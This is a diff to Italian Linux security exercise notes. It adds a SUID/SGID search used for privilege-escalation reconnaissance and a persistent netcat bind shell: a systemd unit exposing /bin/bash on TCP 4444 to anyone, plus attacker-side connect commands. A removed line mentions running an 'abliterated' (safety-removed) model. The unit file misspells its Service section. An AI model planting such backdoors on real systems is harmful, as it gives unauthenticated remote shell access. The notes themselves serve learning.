@@ -26,10 +26,10 @@
 # Cercare tutti gli eseguibili con SUID e SGID
 # Trovare eseguibili che permettono di eseguirli con privilegio di un altro utente
 # attraverso SUID e SGID (Set User ID e Set Group ID)
-# SUID -> quando e' attivo permette di eseguire un file con i permessi di chi lo ha creato
+# SUID ->quando e' attivo permette di eseguire un file con i permessi di chi lo ha creato
 # es. passwd ha il bit SUID attivo ed e' di proprieta' di root -> un utente normale lo puo' usare per modificare la sua password in /etc/shadow
 
-    find -type f -executable -perm -4000 -ls -xdev 2>/dev/null
+find -type f -executable -perm -4000 -ls -xdev 2>/dev/null
     # N.B. 4000 e' per SUID e 2000 per SGID, si puo' adoperare 6000 mettendoli in or con /6000
 
 # Spiegazione parametri individuali: 
@@ -43,9 +43,33 @@
 
 ------------------------------
 
-ollama run qwen4 abliterated TODO
+# Creare uno unit file di Systemd per permettere una shell aperta a tutti sulla rete (netcat in modalità listen con il processo /bin/bash) e provare a connettersi dalla propria macchina usando netcat
 
-Creare uno unit file di Systemd per permettere una shell aperta a tutti sulla rete (netcat in modalità listen con il processo /bin/bash) e provare a connettersi dalla propria macchina usando netcat
+# assicurarsi che la versione di netcat installata supporti -e
+# se non la supporta installare una che lo supporti
+    apt install netcat-traditional
+
+# Creare uno unit file, questo ci permette di sopravvivere il reboot
+# creare file /etc/systemd/system/NOME-SERVIZIO-SCELTO.service con contenuto:
+    [Unit]
+    Description=Netcat bind shell TCP 4444
+    After=network.target
+    
+    [Serivce]
+    Type=simple
+    ExecStart=/usr/bin/nc -lvnp 4444 -e /bin/bash
+    Restart=always
+    RestartSec=2
+    
+    [Install]
+    WantedBy=multi-user.target
+    
+# attivare sul server
+    systemctl daemon-reload
+    systemctl enable --now NOME-SERVIZIO-SCELTO
+
+# sul client (attaccante)
+    nc SERVER-IP 4444
 
 ------------------------------
 
